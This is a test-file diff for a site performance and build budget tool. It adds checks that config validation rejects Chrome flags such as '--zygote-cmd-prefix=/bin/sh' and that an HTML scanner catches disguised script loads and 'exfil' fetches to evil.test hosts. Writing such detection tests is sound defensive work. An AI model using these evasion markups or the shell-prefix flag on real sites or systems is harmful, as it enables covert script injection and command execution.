@@ -193,19 +193,37 @@ describe("speed-budget.mjs config & helper validation", () => {
     assert.equal(routeDesktop.routes[0].thresholds.desktop.performance, 0.9);
     assert.equal(routeDesktop.routes[0].thresholds.desktop.lcpMs, 1500);
 
-    // Route-level per-form-factor thresholds infer routeFormFactors when route.formFactors is omitted,
-    // and reject mismatched form factors when route.formFactors IS explicitly set
+    // Route-level per-form-factor thresholds infer routeFormFactors when top-level had no formFactors/thresholds,
+    // preserve inherited top-level formFactors when top-level configured both, and reject mismatches when explicit
     const routeInferredFfs = validateSpeedConfig({
       routes: [{ path: "/pricing", thresholds: { mobile: { lcpMs: 2000 }, desktop: { lcpMs: 1200 } } }],
     });
     assert.deepEqual(routeInferredFfs.routes[0].formFactors, ["mobile", "desktop"]);
     assert.equal(routeInferredFfs.routes[0].thresholds.desktop.lcpMs, 1200);
+
+    const routePreservesInherited = validateSpeedConfig({
+      formFactors: ["mobile", "desktop"],
+      thresholds: { mobile: { lcpMs: 2500 }, desktop: { lcpMs: 1500 } },
+      routes: [{ path: "/pricing", thresholds: { mobile: { lcpMs: 2200 } } }],
+    });
+    assert.deepEqual(routePreservesInherited.routes[0].formFactors, ["mobile", "desktop"]);
+    assert.equal(routePreservesInherited.routes[0].thresholds.mobile.lcpMs, 2200);
+    assert.equal(routePreservesInherited.routes[0].thresholds.desktop.lcpMs, 1500);
+
     assert.throws(
       () =>
         validateSpeedConfig({
           routes: [{ path: "/pricing", formFactors: ["mobile"], thresholds: { desktop: { lcpMs: 1200 } } }],
         }),
       /not in config\.routes\[0\]\.formFactors/,
+    );
+    assert.throws(
+      () => validateSpeedConfig({ chromeFlags: ["--zygote-cmd-prefix=/bin/sh"], thresholds: { lcpMs: 2000 } }),
+      /process-launcher flag/,
+    );
+    assert.throws(
+      () => validateSpeedConfig({ chromeFlags: ["--load-extension=/tmp/ext"], thresholds: { lcpMs: 2000 } }),
+      /process-launcher flag/,
     );
 
     // Reject typos / unknown keys / out-of-range scores / mixed keys / empty config
@@ -633,18 +651,28 @@ describe("build-budget.mjs config, glob, and linear-time parser tests", () => {
     assert.equal(cssUrlSlashStar.fontFaces.length, 1);
     assert.deepEqual(cssUrlSlashStar.fontFaces[0].srcUrls, ["https://esc-font.evil.test/f.woff2"]);
 
-    // HTML5 foreign content (<svg><title/>), <iframe> raw skip + srcdoc, non-alpha '<1', and quoted JS protocol-relative URLs
+    // HTML5 foreign content (<svg><title/>, <foreignObject>, breakout <div>), <iframe> raw skip + srcdoc with legacy &quot,
+    // script double-escaped state, <meta http-equiv="refresh"> without url= / with whitespace, and quoted '///host' URLs
     const htmlEdge = scanHtmlDocument(
-      '<title>a <b x="</title><svg><title/><circle r="5"/></svg><iframe srcdoc="<script src=&quot;https://srcdoc.evil.test/x.js&quot;></script>"><p title="</iframe><p>x <1 y="</p><script src="https://after-title-nonalpha.evil.test/a.js"></script>"',
+      '<title>a <b x="</title><svg><title/><circle r="5"/><foreignObject><script/>fetch("https://fo.evil.test/a.js")</script></foreignObject></svg><svg><div><script/>fetch("https://breakout.evil.test/b.js")</script><iframe srcdoc="<script src=&quot//srcdoc-nosemi.evil.test/x.js&quot></script>"><p title="</iframe><meta http-equiv="refresh" content="0; https://refresh-nourl.evil.test/"><meta http-equiv="refresh" content="0; url = https://refresh-space.evil.test/"><script><!--\nvar x = "<script></script>";\n// -->\nfetch("https://double-esc.evil.test/d.js");\n</script><p>x <1 y="</p><script src="https://after-title-nonalpha.evil.test/a.js"></script>"',
     );
     assert.deepEqual(
       htmlEdge.resourceUrls.map((r) => r.url).sort(),
-      ["https://after-title-nonalpha.evil.test/a.js", "https://srcdoc.evil.test/x.js"],
+      [
+        "//srcdoc-nosemi.evil.test/x.js",
+        "https://after-title-nonalpha.evil.test/a.js",
+        "https://refresh-nourl.evil.test/",
+        "https://refresh-space.evil.test/",
+      ],
     );
-    const ipv6Text = extractExplicitUrlsFromText('// comment\nfetch("https://[2001:db8::2]/exfil"); fetch("//proto-js.evil.test/p.js");');
+    assert.ok(htmlEdge.inlineScripts.some((s) => s.includes("https://fo.evil.test/a.js")));
+    assert.ok(htmlEdge.inlineScripts.some((s) => s.includes("https://breakout.evil.test/b.js")));
+    assert.ok(htmlEdge.inlineScripts.some((s) => s.includes("https://double-esc.evil.test/d.js")));
+    const ipv6Text = extractExplicitUrlsFromText('// comment\nfetch("https://[2001:db8::2]/exfil"); fetch("//proto-js.evil.test/p.js"); fetch("///triple-slash.evil.test/t.js");');
     assert.deepEqual(ipv6Text, [
       { url: "https://[2001:db8::2]/exfil", isNamespaceContext: false },
       { url: "//proto-js.evil.test/p.js", isNamespaceContext: false },
+      { url: "///triple-slash.evil.test/t.js", isNamespaceContext: false },
     ]);
 
     const doctypeUrls = extractExplicitUrlsFromText('<!DOCTYPE svg><svg onload="fetch(\'https://www.google.com/track\')">');
@@ -822,6 +850,10 @@ body { background: url("https://cdn.example.com/bg.webp"); content: "not url(htt
         `const tracker = "https://analytics.evil.test/collect";\n// ${heavyJs}\n`,
       );
       writeFileSync(path.join(dist, "assets", "vendor-heavy.js.map"), `{"version":3}`);
+      writeFileSync(
+        path.join(dist, "assets", "icon.svg"),
+        `<svg xmlns="http://www.w3.org/2000/svg"><image href="https&#58;//svg-entity.evil.test/p.png"/></svg>`,
+      );
       writeFileSync(path.join(dist, "fonts", "used.woff2"), Buffer.alloc(1024, 0x41));
       writeFileSync(path.join(dist, "fonts", "legacy.ttf"), Buffer.alloc(5000, 0x42));
 
@@ -884,6 +916,7 @@ body { background: url("https://cdn.example.com/bg.webp"); content: "not url(htt
       assert.ok(v.some((x) => x.kind === "allowed-host" && x.reason === "disallowed-host" && x.host === "input-action.evil.test"));
       assert.ok(v.some((x) => x.kind === "allowed-host" && x.reason === "disallowed-host" && x.host === "btn-action.evil.test"));
       assert.ok(v.some((x) => x.kind === "allowed-host" && x.reason === "disallowed-host" && x.host === "svg-image.evil.test"));
+      assert.ok(v.some((x) => x.kind === "allowed-host" && x.reason === "disallowed-host" && x.host === "svg-entity.evil.test"));
       assert.ok(v.some((x) => x.kind === "allowed-host" && x.reason === "disallowed-host" && x.host === "svg-use.evil.test"));
       assert.ok(v.some((x) => x.kind === "allowed-host" && x.reason === "disallowed-host" && x.host === "after-fake-end-script.evil.test"));
       assert.ok(v.some((x) => x.kind === "allowed-host" && x.reason === "disallowed-host" && x.host === "after-fake-end-style.evil.test"));
